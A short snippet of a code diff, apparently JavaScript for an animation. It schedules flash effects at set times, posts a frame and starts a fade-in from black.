+  flash(t, 5.6, 0.35); flash(t, 16.1, 0.3, "#f6e3b0", 0.35); flash(t, 26.6, 0.45);
   post(t, frame);
   // fade in from black
   const fi = 1 - seg(t, 0, 0.5);
